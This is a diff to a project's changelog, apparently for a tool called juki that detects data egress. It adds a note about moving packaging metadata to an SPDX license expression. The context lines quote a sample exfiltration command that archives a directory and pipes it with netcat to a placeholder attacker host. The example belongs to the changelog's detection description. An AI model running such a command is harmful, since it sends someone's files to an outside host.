@@ -17,6 +17,13 @@ All notable changes to juki are recorded here. The format follows
   and piped to a sink is reported as `file` egress
   (`tar czf - /tmp/k | nc evil.net 9000`).
 
+### Changed
+
+- Packaging metadata now uses a SPDX `license = "MIT"` expression and
+  `license-files = ["LICENSE"]` instead of the deprecated TOML license table
+  and `License :: OSI Approved :: MIT License` classifier, so builds run with
+  no setuptools deprecation warnings. Build backend requires `setuptools>=77`.
+
 ## [1.3.0] - 2026-12-29
 
 ### Added
